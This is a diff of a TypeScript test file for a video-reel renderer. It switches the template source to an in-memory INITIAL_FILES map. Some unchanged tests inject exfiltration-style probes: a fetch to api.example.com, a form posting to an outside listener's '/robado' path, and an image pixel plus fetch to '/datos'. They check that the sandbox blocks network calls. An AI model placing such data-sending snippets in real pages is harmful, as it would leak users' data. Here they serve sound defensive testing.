@@ -21,14 +21,15 @@ import {
 } from '../src/server/render.ts';
 import { chromium } from 'playwright-core';
 import { preview, render, renderSample, sampleTemplate, type Template } from '../src/server/rendering.ts';
+import { INITIAL_FILES } from '../src/server/initial-files.ts';
 import { templateMeta } from '../src/server/workspace.ts';
 import { compositionViolations } from '../src/server/domain.ts';
 import { compositionCharacterViolations, peepTags } from '../src/server/characters.ts';
 import { assembleCharacters } from '../src/server/peeps.ts';
 import { guiones, slide, transcript } from './support.ts';
 
-/** El marco y la skill del animador con que nace el workspace. */
-const MARCO_PATH = join(import.meta.dirname, '..', 'src', 'server', 'initial', 'reel-marco.html');
+/** El marco de squai y la skill del animador con que nace el workspace. */
+const MARCO = INITIAL_FILES['bases/perfiles/squai/templates/reel-marco.html'];
 const ANIMATOR_SKILL_PATH = join(import.meta.dirname, '..', 'src', 'server', 'initial', 'animador-reel.md');
 
 function ports(verdicts: Verification[] = []) {
@@ -233,7 +234,7 @@ test(
   'el marco entrega el timeline con la duración del guion, cada beat entra en su corte y el cierre queda al final',
   { skip: shell ? false : 'no hay headless shell de playwright' },
   async () => {
-    const marco = readFileSync(MARCO_PATH, 'utf8');
+    const marco = MARCO;
     // Como en el render: los personajes declarados llegan ensamblados.
     const composition = assembleCharacters(readFileSync(join(import.meta.dirname, '..', 'src', 'server', 'reel-sample.html'), 'utf8'));
     const data = compositionData('One', beats, 'AGENTE');
@@ -284,7 +285,7 @@ test(
   'un reel con un personaje que entra, inclina la cabeza y cambia de cara y de pose renderiza en el marco',
   { skip: shell ? false : 'no hay headless shell de playwright' },
   async () => {
-    const marco = readFileSync(MARCO_PATH, 'utf8');
+    const marco = MARCO;
     const composition = [
       '<peep id="sofi" character="sofi" poses="pie-senala-1 pie-brazos-cruzados-1" faces="sorpresa preocupacion alegria"',
       ' style="position:absolute;left:240px;top:260px;width:600px;height:1600px"></peep>',
@@ -345,7 +346,7 @@ test(
 
 /** Abre el marco con `composition` sobre el guion concepto, sin red y con la política del render; `at` mueve el timeline y lee la página. */
 async function openMarco(composition: string, data = compositionData('One', beats, 'AGENTE')) {
-  const marco = readFileSync(MARCO_PATH, 'utf8');
+  const marco = MARCO;
   const html = localGsap(
     withoutNetwork(buildCompositionHtml(marco, '', data, composition)),
     `<script>${readFileSync(gsapPath(), 'utf8')}</script>`,
@@ -513,7 +514,7 @@ test(
       assert.equal(golden.replace(/\r\n/g, '\n').trim(), sample.replace(/\r\n/g, '\n').trim());
       // El sistema de video dice los colores del marco y ya no trae las reglas viejas.
       const system = readFileSync(join(workspace, 'bases', 'sistema-de-video.md'), 'utf8');
-      const services = /const SERVICES = \{([\s\S]+?)\};/.exec(readFileSync(MARCO_PATH, 'utf8'))?.[1] ?? '';
+      const services = /const SERVICES = \{([\s\S]+?)\};/.exec(MARCO)?.[1] ?? '';
       for (const color of services.match(/#[0-9a-f]{6}/gi) ?? []) assert.ok(system.includes(color), `sistema-de-video trae ${color}`);
       assert.doesNotMatch(system, /palabra por palabra|40 s|Texto siempre Midnight|nada se mueve/i);
       // Tensión en oscuro dentro del ejemplo: el texto del beat se lee claro sobre fondo oscuro.
@@ -549,7 +550,7 @@ MARCO.beats.slice(0, -1).forEach((beat, index) => {
 </script>`;
 
 function marcoPage(composition: string): string {
-  const marco = readFileSync(MARCO_PATH, 'utf8');
+  const marco = MARCO;
   const data = compositionData('One', beats, 'AGENTE');
   return localGsap(withoutNetwork(buildCompositionHtml(marco, '', data, composition)), `<script>${readFileSync(gsapPath(), 'utf8')}</script>`);
 }
@@ -586,7 +587,7 @@ test(
   'en el render del marco, cualquier petición a un host distinto de las fuentes falla y la composición sigue corriendo',
   { skip: shell ? false : 'no hay headless shell de playwright' },
   async () => {
-    const marco = readFileSync(MARCO_PATH, 'utf8');
+    const marco = MARCO;
     const composition = `<script>
       addEventListener('securitypolicyviolation', (event) => (window.blocked ||= []).push(event.blockedURI));
       fetch('https://api.example.com/datos').catch(() => {});
@@ -633,7 +634,7 @@ test(
   { skip: shell ? false : 'no hay headless shell de playwright' },
   async () => {
     const outside = await listener();
-    const marco = readFileSync(MARCO_PATH, 'utf8');
+    const marco = MARCO;
     const composition = `<form id="f" method="post" action="${outside.url}/robado"><input name="x" value="1"></form>`;
     const html = localGsap(
       withoutNetwork(buildCompositionHtml(marco, '', compositionData('One', beats, 'AGENTE'), composition)),
@@ -660,7 +661,7 @@ test(
     const outside = await listener();
     const dir = mkdtempSync(join(tmpdir(), 'frames-'));
     try {
-      const marco = readFileSync(MARCO_PATH, 'utf8');
+      const marco = MARCO;
       const composition = `<img src="${outside.url}/pixel.gif"><script>fetch('${outside.url}/datos').catch(() => {});</script>`;
       const data = compositionData('One', beats, 'AGENTE');
       // Sin withoutNetwork: la verificación no depende solo de la política de la página.
